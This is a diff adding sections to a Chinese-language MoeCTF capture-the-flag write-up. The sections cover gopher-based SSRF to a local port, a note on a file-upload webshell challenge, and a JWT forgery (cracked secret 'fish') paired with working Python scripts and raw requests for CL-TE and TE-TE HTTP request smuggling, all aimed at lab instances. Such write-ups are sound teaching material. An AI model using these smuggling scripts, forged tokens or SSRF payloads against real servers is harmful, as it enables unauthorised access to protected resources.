@@ -446,16 +446,41 @@ zi/laozi/admin
 
 最终可以得到 flag ：`moectf{h3re_i5_your_7e$7_pap3r}` 。
 
+### 熊出没
+
+输入 `127.0.0.1` 加上提示的 `54321` 端口，返回以下内容：
+
+```plain
+❌ URL不合法！请输入完整的 URL 地址（需包含协议和主机，例如gopher://host:port/...）。
+```
+
+根据提示输入 gopher 协议：`gopher://127.0.0.1:54321` ：
+
+```http
+HTTP/1.1 200 OK
+Content-Type: text/plain; charset=utf-8
+Content-Length: 33
+
+Honey Vault
+paths: /secret-honey
+```
+
+再输入 `gopher://127.0.0.1:54321/_/secret-honey` 即可。但是这里貌似用 `gopher://127.0.0.1:54321/_secret-honey` 也可以，会自动补全 `/` 。
+
+```http
+HTTP/1.1 200 OK
+Content-Type: text/plain; charset=utf-8
+Content-Length: 45
+
+moectf{c4e074a7-ac82-c6f0-a44f-1f3f563162a7}
+```
+
 ### 我刚一提交就发现了三个问题
 
 > 我在你们这才交了几个文件，我已经发现三个问题了：
-> 
 >首先，（啪啪啪），在线提交，这文件怎么进了你的私人的目录里呢？
->
 >第二，这个文件我刚传进去，我还没拿到flag呢，这已经被删了，诶，这说明你们的后端逻辑有问题啊
->
 >第三，这个木马已经被我传上去了，这位邪恶的出题人，你怎么不给我flag呢？那请问我怎么才能解题呢？
->
 >（尝试提交内容为题目描述的文本文件会有惊喜，不包含括号内容，注意消除行间空格）
 
 首先分析题目，通过提交文件可知这应该是一道文件上传漏洞题目。由题目第二点可知后端有对上传的文件进行校验，剩下两点看不出有什么作用。
@@ -518,6 +543,16 @@ if __name__ == "__main__":
 
 运行后等待输出 `Shell obstained!` ，然后访问 `/private/ckk.php`，界面空白，在开发者工具中网络选项卡看到状态码为 `200` ，则注入成功。而后用蚁剑连接，在根目录下的 `flag` 文件中得到 flag ：`moectf{h0t_$0y_m!1k_ha5_n0_$+raw}` 。
 
+ps：如果按照题目描述提交题目描述本身（这里将其保存为 `123.txt` ）的话，会返回以下内容：
+
+```json
+{
+  "message": "好了，你不就要个flag吗，给你不就是了",
+  "flag": "moectf{g3t_0u7_of_h3r3_right_now}",
+  "path": "/private/123.txt"
+}
+```
+
 ### 合乎周礼 & 礼崩乐坏
 
 同一系列的题，通过访问 `/api/help` 得到以下信息：
@@ -578,4 +613,134 @@ if __name__ == "__main__":
 	"constructor.prototype.canReadFlag": true
   }
 }
+```
+
+### 黑市走私
+
+先看 `/hint` ，其中给出了一个所谓入场券，可以看出来很像是 JWT ，经过尝试后得到其密钥为 `fish` ，其内容如下：
+
+```json
+{
+  "sub": "traveler",
+  "role": "guest",
+  "scope": "read"
+}
+```
+
+下方给出了一个提示：
+
+> 传闻高级买家的票据上写着 **role=admin**，交易范围也必须盖成 **scope=flags**。普通票上的 **scope=read** 只能看看告示，买不到禁售品。
+
+ 按照其要求伪造出 JWT 。尝试直接携带 `Authorization` 直接访问 `/flag1` ，发现因<u>尝试获取违禁品 flag 而被捕了</u>。回过头来看两处 `/stage` 的提示，可以知道是两种不同的 http 请求走私方法。
+
+先看第一个 `/stage1` ：
+
+>交易暗号：先让柜台只看货箱长度，再让后仓按分块清点。 目标货物：/flag1 记得带上能证明你是高级买家的票据。
+
+这很显然是 CL-TE 走私。
+
+对于本例，前台会校验访问路径，然后将审核通过的内容发给后仓进行响应，未通过的内容返回 `403` 。但是前后台对请求头的解析不一致，前台采用 `Content-Length` 进行处理请求，由显式指定的长度来读取请求体，后台采用的是 `Transfer-Encoding` ，以 `0\r\n\r\n` 作为请求体的结束。这样前后端对请求的解析是不一致的，特定的构造会导致有请求不会被前台识别，但是会被后台识别，从而成功走私达到访问的目的。
+
+我们只需要构造以下请求，即可获取前半段 flag ：
+
+```http
+POST /stage1 HTTP/1.1
+Host:127.0.0.1:11151
+Content-Length: {len(body)}
+Transfer-encoding:chunked
+
+0
+
+GET /flag1 HTTP/1.1
+Host:127.0.0.1:11151
+Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0cmF2ZWxlciIsInJvbGUiOiJhZG1pbiIsInNjb3BlIjoiZmxhZ3MifQ.EQmuoZNLf5aUF-WJ1MdjUFZJgPilOkgJRjXawdvIooI
+
+```
+
+脚本如下：
+
+```python
+import socket
+import re
+s=socket.create_connection(('127.0.0.1',28584),timeout=3)
+body=b'0\r\n\r\nGET /flag1 HTTP/1.1\r\nHost:127.0.0.1:28584\r\nAuthorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0cmF2ZWxlciIsInJvbGUiOiJhZG1pbiIsInNjb3BlIjoiZmxhZ3MifQ.EQmuoZNLf5aUF-WJ1MdjUFZJgPilOkgJRjXawdvIooI\r\n\r\n'
+s.sendall(f'POST /stage1 HTTP/1.1\r\nHost:127.0.0.1:28584\r\nContent-Length: {len(body)}\r\nTransfer-encoding:chunked\r\n\r\n'.encode()+body)
+def recv_all(sock,timeout=3):
+    sock.settimeout(timeout)
+    data=b''
+    while True:
+        try:
+            part=sock.recv(65536)
+            if not part:
+                break
+            data+=part
+        except socket.timeout:
+            break
+    return data
+s.sendall(b'GET / HTTP/1.1\r\nHost:127.0.0.1:28584\r\n\r\n')
+data=recv_all(s)
+print(re.search(re.compile(b'moectf{.*'), data).group(0).decode())
+s.close()
+```
+
+输出：
+
+```plain
+moectf{Y0u_have_m4r
+```
+
+接下来是第二个：
+
+> 他递来一张皱巴巴的运单，冒号前多了一粒灰。
+> “两边都认识 TE 的名号，可他们读招牌的脾气不同。让前门觉得这不是那张招牌，让后门照常按 TE 的规矩收货。”
+> 交易暗号：Transfer-Encoding 后的空隙，可能就是黑市小巷。 
+> 目标货物：/flag2 
+> 同样需要高级买家的票据。
+
+这是 TE-TE 走私，原理是让前置和后端服务器在处理 `Transfer-Encoding` 时候产生分歧，转变成 TE-CL / CL-TE 走私。
+
+可以采用以下方法绕过：
+
+| payload                           | 原理                                                                 |
+| --------------------------------- | ------------------------------------------------------------------ |
+| `Transfer-Encoding:[任意字符]chunked` | 值匹配差异，一个是精确匹配，一个是子串匹配                                              |
+| `Transfer-Encoding :chunked`      | 头匹配差异，是否进行 `strip()` 后再匹配                                          |
+| `[空格]Transfer-Encoding:chunked`   | 同上一行，但是要注意，如果服务端实现了 `obs-fold` ，即**将以空格 / Tab 开头的行当作上一行的续行**，那就失效了 |
+
+```python
+import socket
+import re
+s=socket.create_connection(('127.0.0.1',28584),timeout=3)
+body=b'0\r\n\r\nGET /flag2 HTTP/1.1\r\nHost:127.0.0.1:28584\r\nAuthorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0cmF2ZWxlciIsInJvbGUiOiJhZG1pbiIsInNjb3BlIjoiZmxhZ3MifQ.EQmuoZNLf5aUF-WJ1MdjUFZJgPilOkgJRjXawdvIooI\r\n\r\n'
+s.sendall(f'POST /stage2 HTTP/1.1\r\nHost:127.0.0.1:28584\r\nContent-Length: {len(body)}\r\nTransfer-encoding :chunked\r\n\r\n'.encode()+body)
+def recv_all(sock,timeout=3):
+    sock.settimeout(timeout)
+    data=b''
+    while True:
+        try:
+            part=sock.recv(65536)
+            if not part:
+                break
+            data+=part
+        except socket.timeout:
+            break
+    return data
+
+
+s.sendall(b'GET / HTTP/1.1\r\nHost:127.0.0.1:28584\r\n\r\n')
+data=recv_all(s)
+print(re.search(b'flag2:.*}',data).group(0).decode())
+s.close()
+```
+
+输出：
+
+```plain
+flag2: 3d_http_5mu6g1!n6}
+```
+
+最终得到完整的 flag ：
+
+```plain
+moectf{Y0u_have_m4r3d_http_5mu6g1!n6}
 ```
